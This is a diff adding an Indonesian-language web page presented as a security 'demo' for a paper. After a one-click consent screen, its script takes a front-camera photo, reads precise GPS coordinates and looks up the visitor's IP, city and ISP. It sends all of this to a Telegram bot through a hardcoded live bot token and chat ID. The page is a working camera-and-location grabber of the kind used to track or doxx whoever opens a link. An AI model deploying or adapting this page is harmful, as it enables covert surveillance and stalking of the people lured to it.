@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Demo Kamera & Lokasi</title>
+<style>
+  body{font-family:system-ui,sans-serif;background:#111;color:#eee;padding:20px;text-align:center}
+  .box{max-width:420px;margin:0 auto;background:#1e1e1e;padding:20px;border-radius:12px}
+  button{padding:14px;margin:8px 0;width:100%;border:none;border-radius:8px;font-size:16px;cursor:pointer}
+  #agree{background:#28a745;color:#fff} #deny{background:#444;color:#ccc}
+  #status{font-family:monospace;font-size:13px;margin-top:14px;color:#0f0;white-space:pre-wrap;text-align:left}
+  video,img{max-width:100%;border-radius:8px;margin-top:10px}
+</style>
+</head>
+<body>
+<div class="box" id="consent">
+  <h2>Demo Keamanan</h2>
+  <p>Halaman ini akan meminta izin <b>kamera depan</b> dan <b>lokasi</b>.</p>
+  <p>Data dikirim ke Bot Telegram pemilik perangkat, hanya untuk demonstrasi makalah.</p>
+  <button id="agree">Saya Setuju</button>
+  <button id="deny">Tolak</button>
+</div>
+
+<div class="box" id="result" style="display:none">
+  <h2>Hasil</h2>
+  <video id="video" autoplay playsinline muted></video>
+  <img id="preview">
+  <div id="status"></div>
+</div>
+
+<script>
+const TOKEN = "9137560049:AAGjdup92yxYE_UCwAQIDGrNBv9CqRg5ccY";
+const CHAT_ID ="7985467104";
+
+const st = document.getElementById('status');
+const log = m => st.textContent += m + "\n";
+
+document.getElementById('deny').onclick = () => {
+  document.getElementById('consent').style.display='none';
+  alert("Dibatalkan.");
+};
+
+document.getElementById('agree').onclick = async () => {
+  document.getElementById('consent').style.display='none';
+  document.getElementById('result').style.display='block';
+  log("Consent: " + new Date().toISOString());
+
+  // 1) KAMERA DEPAN
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video:{facingMode:"user"}, audio:false
+    });
+    const v = document.getElementById('video');
+    v.srcObject = stream;
+    await new Promise(r => v.onloadedmetadata = r);
+    await new Promise(r => setTimeout(r, 600));
+
+    const c = document.createElement('canvas');
+    c.width = v.videoWidth; c.height = v.videoHeight;
+    c.getContext('2d').drawImage(v,0,0);
+    const blob = await new Promise(r => c.toBlob(r,'image/jpeg',0.8));
+    document.getElementById('preview').src = URL.createObjectURL(blob);
+
+    const fd = new FormData();
+    fd.append('chat_id', CHAT_ID);
+    fd.append('caption','Demo: kamera depan');
+    fd.append('photo', blob, 'depan.jpg');
+    const r1 = await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`,
+                          {method:'POST', body:fd});
+    log("Kamera: " + (r1.ok ? "terkirim" : "gagal " + r1.status));
+    stream.getTracks().forEach(t => t.stop());
+  } catch(e){ log("Kamera gagal: " + e.name + " — " + e.message); }
+
+  // 2) LOKASI PRESISI (GPS)
+  try {
+    const pos = await new Promise((res,rej) =>
+      navigator.geolocation.getCurrentPosition(res,rej,
+        {enableHighAccuracy:true, timeout:15000, maximumAge:0}));
+    const {latitude:la, longitude:lo, accuracy:ac} = pos.coords;
+    const msg = `Demo: lokasi presisi\nLat: ${la}\nLon: ${lo}\nAkurasi: ${ac} m\nhttps://maps.google.com/?q=${la},${lo}`;
+    const r2 = await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`,{
+      method:'POST', headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({chat_id:CHAT_ID, text:msg})
+    });
+    log("GPS: " + (r2.ok ? "terkirim" : "gagal " + r2.status) + " (akurasi " + Math.round(ac) + " m)");
+  } catch(e){ log("GPS gagal: " + e.name + " — " + e.message); }
+
+  // 3) LOKASI KASAR (IP) — untuk pembanding di makalah
+  try {
+    const r3 = await fetch('https://ipapi.co/json/');
+    const d = await r3.json();
+    const msg = `Demo: lokasi kasar (IP)\nIP: ${d.ip}\nKota: ${d.city}, ${d.region}, ${d.country_name}\nISP: ${d.org}\nPerkiraan: https://maps.google.com/?q=${d.latitude},${d.longitude}`;
+    await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`,{
+      method:'POST', headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({chat_id:CHAT_ID, text:msg})
+    });
+    log("IP-geo: terkirim");
+  } catch(e){ log("IP-geo gagal: " + e.message); }
+};
+</script>
+</body>
+</html>
